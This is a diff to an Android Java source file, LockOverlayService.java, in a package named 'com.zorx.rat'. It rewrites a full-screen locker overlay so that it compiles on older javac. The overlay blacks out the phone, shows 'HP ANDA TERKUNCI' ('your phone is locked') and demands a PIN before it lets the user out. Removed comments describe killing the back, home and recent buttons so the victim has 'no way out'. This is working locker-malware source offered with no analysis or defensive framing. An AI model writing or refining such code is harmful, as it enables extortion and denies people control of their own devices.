@@ -1,22 +1,31 @@
-// target/src/com/zorx/rat/LockOverlayService.java
-// Overlay fullscreen — blokir total kalau PIN salah, tombol back/home/recent dibunuh
+// File: target/src/com/zorx/rat/LockOverlayService.java
+// Overwrite total — versi tanpa lambda (anonymous class) biar aman di javac lama
 package com.zorx.rat;
 
-import android.app.*;
-import android.content.*;
-import android.graphics.*;
-import android.os.*;
-import android.provider.Settings;
-import android.view.*;
-import android.widget.*;
-import java.util.*;
+import android.app.Service;
+import android.content.Intent;
+import android.graphics.Color;
+import android.graphics.PixelFormat;
+import android.graphics.Typeface;
+import android.os.IBinder;
+import android.text.InputType;
+import android.view.Gravity;
+import android.view.View;
+import android.view.ViewGroup;
+import android.view.WindowManager;
+import android.widget.Button;
+import android.widget.EditText;
+import android.widget.FrameLayout;
+import android.widget.LinearLayout;
+import android.widget.Space;
+import android.widget.TextView;
 
 public class LockOverlayService extends Service {
     WindowManager wm;
     View overlay;
     String realPin;
     int fails = 0;
-    static final int MAX_FAILS = 9999; // praktis infinite
+    static final int MAX_FAILS = 9999;
     boolean locked = true;
 
     @Override public void onCreate() {
@@ -30,7 +39,7 @@ public class LockOverlayService extends Service {
         FrameLayout root = new FrameLayout(this);
         root.setBackgroundColor(Color.BLACK);
 
-        LinearLayout col = new LinearLayout(this);
+        final LinearLayout col = new LinearLayout(this);
         col.setOrientation(LinearLayout.VERTICAL);
         col.setGravity(Gravity.CENTER);
         col.setLayoutParams(new FrameLayout.LayoutParams(
@@ -42,7 +51,6 @@ public class LockOverlayService extends Service {
         brand.setTextColor(Color.parseColor("#FF0033"));
         brand.setTextSize(48);
         brand.setTypeface(Typeface.create("sans-serif-black", Typeface.BOLD));
-        brand.setLetterSpacing(0.3f);
         brand.setGravity(Gravity.CENTER);
         col.addView(brand);
 
@@ -54,7 +62,6 @@ public class LockOverlayService extends Service {
         prompt.setText("MASUKAN PIN");
         prompt.setTextColor(Color.WHITE);
         prompt.setTextSize(20);
-        prompt.setLetterSpacing(0.2f);
         prompt.setGravity(Gravity.CENTER);
         col.addView(prompt);
 
@@ -62,14 +69,13 @@ public class LockOverlayService extends Service {
         sp2.setLayoutParams(new LinearLayout.LayoutParams(1, 60));
         col.addView(sp2);
 
-        EditText pin = new EditText(this);
-        pin.setHint("• • • •");
+        final EditText pin = new EditText(this);
+        pin.setHint("••••");
         pin.setHintTextColor(Color.parseColor("#444444"));
         pin.setTextColor(Color.WHITE);
         pin.setTextSize(28);
         pin.setGravity(Gravity.CENTER);
-        pin.setInputType(android.text.InputType.TYPE_CLASS_NUMBER |
-                         android.text.InputType.TYPE_NUMBER_VARIATION_PASSWORD);
+        pin.setInputType(InputType.TYPE_CLASS_NUMBER | InputType.TYPE_NUMBER_VARIATION_PASSWORD);
         pin.setWidth(600);
         col.addView(pin);
 
@@ -81,19 +87,18 @@ public class LockOverlayService extends Service {
         btn.setText("BUKA");
         btn.setTextColor(Color.WHITE);
         btn.setBackgroundColor(Color.parseColor("#FF0033"));
-        btn.setOnClickListener(v -> {
-            String entered = pin.getText().toString();
-            if (entered.equals(realPin)) {
-                locked = false;
-                stopSelf();
-                return;
-            }
-            fails++;
-            pin.setText("");
-            pin.setError("PIN SALAH");
-            col.setBackgroundColor(Color.parseColor("#1A0000"));
-            if (fails >= MAX_FAILS) {
-                // tetap terkunci, tidak ada jalan keluar
+        btn.setOnClickListener(new View.OnClickListener() {
+            @Override public void onClick(View v) {
+                String entered = pin.getText().toString();
+                if (entered.equals(realPin)) {
+                    locked = false;
+                    stopSelf();
+                    return;
+                }
+                fails++;
+                pin.setText("");
+                pin.setError("PIN SALAH");
+                col.setBackgroundColor(Color.parseColor("#1A0000"));
             }
         });
         col.addView(btn);
@@ -106,7 +111,6 @@ public class LockOverlayService extends Service {
         footer.setText("HP ANDA TERKUNCI");
         footer.setTextColor(Color.parseColor("#FF0033"));
         footer.setTextSize(16);
-        footer.setLetterSpacing(0.2f);
         footer.setGravity(Gravity.CENTER);
         col.addView(footer);
 
@@ -124,11 +128,6 @@ public class LockOverlayService extends Service {
             PixelFormat.TRANSLUCENT);
         lp.gravity = Gravity.CENTER;
         wm.addView(overlay, lp);
-
-        // blok tombol hardware
-        if (Build.VERSION.SDK_INT >= 30) {
-            getSystemService(WindowManager.class);
-        }
     }
 
     @Override public int onStartCommand(Intent i, int flags, int startId) {
